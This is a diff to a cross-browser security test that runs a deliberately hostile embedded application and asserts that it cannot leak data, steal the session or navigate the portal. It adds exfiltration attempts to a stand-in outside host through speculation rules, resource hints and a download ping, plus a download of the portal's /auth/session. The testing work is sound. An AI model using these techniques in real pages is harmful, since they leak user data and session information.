@@ -212,7 +212,12 @@ async function attack({ portal, outside, door }) {
     "a socket": () => opened(() => new WebSocket(outside.replace("http", "ws") + "/socket"), "open"),
     "a stream": () => opened(() => new EventSource(outside + "/stream"), "open"),
     "a beacon": () => { navigator.sendBeacon(outside + "/beacon", "it knows"); return no; },
-    "a hint": () => { for (const rel of ["prefetch", "preload", "prerender"]) document.head.append(Object.assign(document.createElement("link"), { rel, href: outside + "/" + rel, as: "image" })); return no; },
+    "a hint": () => { for (const rel of ["prefetch", "preload", "prerender", "modulepreload", "preconnect", "dns-prefetch"]) document.head.append(Object.assign(document.createElement("link"), { rel, href: outside + "/" + rel, as: "image" })); return no; },
+    "a page read before it is asked for": () => {
+      const urls = [outside + "/rules?what=it+knows"], rules = JSON.stringify({ prefetch: [{ urls, eagerness: "immediate" }], prerender: [{ urls, eagerness: "immediate" }] });
+      document.head.append(Object.assign(document.createElement("script"), { type: "speculationrules", textContent: rules }));
+      return no;
+    },
     "from a worker": () => new Promise((done) => {
       const worker = new Worker(URL.createObjectURL(new Blob([`fetch(${JSON.stringify(outside + "/worker")}, { mode: "no-cors" }).then(() => postMessage("answered"), () => postMessage("no"))`])));
       Object.assign(worker, { onmessage: ({ data }) => done(data), onerror: () => done(no) });
@@ -239,6 +244,8 @@ const LEAVE = {
   "the whole page": ({ outside }) => { top.location.href = outside + "/top"; },
   "the whole page, with a link": ({ outside }) => { document.body.insertAdjacentHTML("beforeend", `<a id="top" target="_top" href="${outside}/link">.</a>`); document.querySelector("#top").click(); },
   "another tab, with a link": ({ outside }) => { document.body.insertAdjacentHTML("beforeend", `<a id="tab" target="_blank" href="${outside}/tab">.</a>`); document.querySelector("#tab").click(); },
+  "a file from outside": ({ outside }) => { document.body.insertAdjacentHTML("beforeend", `<a id="file" download href="${outside}/file?what=it+knows" ping="${outside}/ping">.</a>`); document.querySelector("#file").click(); },
+  "a file of the portal": ({ portal }) => { document.body.insertAdjacentHTML("beforeend", `<a id="file" download href="${portal}/auth/session">.</a>`); document.querySelector("#file").click(); },
   "a form to the portal": ({ portal }) => { document.body.insertAdjacentHTML("beforeend", `<form id="f" method="post" action="${portal}/auth/logout"></form>`); document.querySelector("#f").submit(); },
   "a form outside, in the whole page": ({ outside }) => { document.body.insertAdjacentHTML("beforeend", `<form id="f" method="post" target="_top" action="${outside}/form"><input name="a" value="it knows"></form>`); document.querySelector("#f").submit(); },
   "what it asks of the page around": ({ outside, portal }) => { for (const what of ["go", "push", "stay", "open", "here"]) for (const at of [outside + "/asked", portal + "/equipo/", "/equipo/", "//example.invalid/", "/citas/../equipo/", "/citas/%2e%2e/equipo/", "/citas\\..\\equipo/", "javascript:document.title=1", "/auth/logout", "/next/clientes/?cliente=cl_1&otra=1", null, {}]) parent.postMessage({ oiksys: what, at, page: "x" }, "*"); },
@@ -260,8 +267,9 @@ for (const { name, launch, context } of browsers()) test(`a hostile application 
   t.after(() => browser.close());
   const own = await browser.newContext(context), session = await company.signedIn(OWNER);
   await own.addCookies([session]);
-  const page = await own.newPage();
+  const page = await own.newPage(), given = [];
   page.setDefaultTimeout(15_000);
+  page.on("download", (file) => given.push(file.url()));
   const inside = page.frameLocator(".ok-stage iframe"), open = async () => { await page.goto(address + "/citas/"); await inside.locator("h1", { hasText: /^Citas$/ }).waitFor(); };
   // Who administers opens it: there is nobody who could lose more.
   await t.test("it reads nothing of anybody and calls nobody", async () => {
@@ -282,6 +290,7 @@ for (const { name, launch, context } of browsers()) test(`a hostile application 
     for (const frame of page.frames().slice(1)) assert.ok(!frame.url().startsWith(address) || frame.url().startsWith(address + "/_app/"), frame.url());
   });
   assert.deepEqual(arrived, [], "nothing arrived outside");
+  assert.deepEqual(asked.filter(({ url, site }) => url === "/auth/session" && site !== "same-origin"), [], "nor did it ask the portal who they are");
   // The page around it opens the frame, with the session, which the door does not look at. What the application asks for
   // goes without it, its frame never asked the portal for another page, and nothing changed anything.
   assert.deepEqual(asked.filter(({ cookie, url, dest }) => cookie && url.startsWith("/_app/") && dest !== "iframe"), []);
@@ -291,4 +300,5 @@ for (const { name, launch, context } of browsers()) test(`a hostile application 
   const [kept] = (await own.cookies(address)).filter(({ name }) => name === session.name);
   assert.equal(kept?.value, session.value, "the session is the same one");
   assert.equal((await own.cookies(address)).length, 1);
+  t.diagnostic("downloads that were begun: " + JSON.stringify(given));
 });
